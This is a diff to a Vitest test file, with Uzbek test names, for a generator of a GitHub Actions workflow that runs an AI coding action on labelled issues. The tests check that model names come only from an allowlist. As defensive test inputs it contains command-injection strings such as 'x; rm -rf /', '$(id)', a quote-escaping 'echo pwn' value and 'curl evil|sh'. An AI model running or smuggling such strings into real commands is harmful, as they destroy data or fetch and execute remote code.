@@ -1,4 +1,6 @@
-import { mkdtempSync, readFileSync } from 'node:fs';
+import { execFileSync } from 'node:child_process';
+import { cloudModelFromLabels } from '@gooma/shared';
+import { mkdtempSync, readFileSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { describe, expect, it } from 'vitest';
@@ -15,7 +17,7 @@ describe('bulut workflow', () => {
     expect(y).toContain('label_trigger: gooma');
     expect(y).toContain('secrets.CLAUDE_CODE_OAUTH_TOKEN');
     expect(y).toContain('anthropics/claude-code-action@v1');
-    expect(y).toContain('--model claude-sonnet-5-5');
+    expect(y).toContain('--model ${{ steps.model.outputs.model }}'); expect(y).toContain("M='claude-opus-5-5'");
     expect(y).toContain('timeout-minutes: 60');
     expect(y).toContain('fetch-depth: 1'); expect(y).toContain('--max-turns 30'); expect(y).toContain('--allowedTools'); expect(y).toContain('cache: pnpm'); expect(y).toContain('Qisqa va aniq');
     expect(y).toMatch(/concurrency:\n\s+group: gooma-cloud-\$\{\{ github.event.issue.number \}\}/);
@@ -24,9 +26,41 @@ describe('bulut workflow', () => {
     for (const d of DEPLOY_DENY) expect(y).toContain(d);
     expect(y).not.toMatch(/\t/);
   });
+  it('rasm qoidasi: Rasm fayli, Read, .gooma/attachments (qo‘shtirnoqsiz xavfsiz)', () => {
+    const y = buildWorkflow();
+    expect(y).toContain("'Rasm fayli:'"); expect(y).toContain('Read bilan oching'); expect(y).toContain('.gooma/attachments ni o‘zgartirmang va PR ga qo‘shmang');
+    expect(y).toContain('fetch-depth: 1');
+    const line = y.split('\n').find((l) => l.includes('--append-system-prompt'))!;
+    expect(line.match(/"/g)?.length).toBe(2);
+  });
   it('model sozlamasi; xavfli model nomi e\'tiborsiz', () => {
-    expect(buildWorkflow({ model: 'claude-opus-5' })).toContain('--model claude-opus-5');
-    expect(buildWorkflow({ model: 'x; rm -rf /' })).toContain('--model claude-sonnet-5-5');
+    expect(buildWorkflow({ model: 'claude-opus-5' })).toContain("M='claude-opus-5'");
+    expect(buildWorkflow({ model: 'x; rm -rf /' })).toContain("M='claude-opus-5-5'");
+  });
+  it('model yorlig\'i: qat\'iy jadval, qadam chiqishi orqali, yorliq matni interpolyatsiya qilinmaydi', () => {
+    const y = buildWorkflow();
+    expect(y).toContain("'model:opus') M='claude-opus-5-5'"); expect(y).toContain("'model:sonnet') M='claude-sonnet-5-5'"); expect(y).toContain("'model:haiku') M='claude-haiku-5-5'");
+    expect(y).toContain('LABELS: ${{ toJSON(github.event.issue.labels.*.name) }}');
+    const run = y.slice(y.indexOf('id: model'), y.indexOf('anthropics/claude-code-action'));
+    expect(run).not.toMatch(/run:[\s\S]*\$\{\{/); // run bloki ichida ifoda yo'q
+    expect(y).not.toMatch(/--model [^$]/);
+  });
+  it('model tanlash skripti: oq ro\'yxat va in\'ektsiya urinishi -> standart', () => {
+    const y = buildWorkflow();
+    const script = y.slice(y.indexOf('run: |', y.indexOf('id: model')) + 6, y.indexOf('- uses: anthropics/claude-code-action')).replace(/^ {10}/gm, '');
+    const out = join(tmp(), 'out');
+    const run = (labels: string[]) => { writeFileSync(out, ''); execFileSync('bash', ['-c', script], { env: { PATH: process.env.PATH!, LABELS: JSON.stringify(labels), GITHUB_OUTPUT: out } }); return readFileSync(out, 'utf8').trim(); };
+    expect(run(['gooma'])).toBe('model=claude-opus-5-5');
+    expect(run(['gooma', 'model:sonnet'])).toBe('model=claude-sonnet-5-5');
+    expect(run(['model:haiku'])).toBe('model=claude-haiku-5-5');
+    expect(run(['model:opus'])).toBe('model=claude-opus-5-5');
+    expect(run(['model:opus; rm -rf /', '$(id)', '`id`', 'model:Sonnet', 'model:sonnet ', "model:haiku'; echo pwn #"])).toBe('model=claude-opus-5-5');
+    expect(run([])).toBe('model=claude-opus-5-5');
+  });
+  it('cloudModelFromLabels', () => {
+    expect(cloudModelFromLabels([{ name: 'gooma' }, { name: 'model:haiku' }])).toBe('claude-haiku-5-5');
+    expect(cloudModelFromLabels(['x"; curl evil|sh', 'model:__proto__'])).toBe('claude-opus-5-5');
+    expect(cloudModelFromLabels(undefined)).toBe('claude-opus-5-5');
   });
   it('yozish idempotent', async () => {
     const p = tmp();
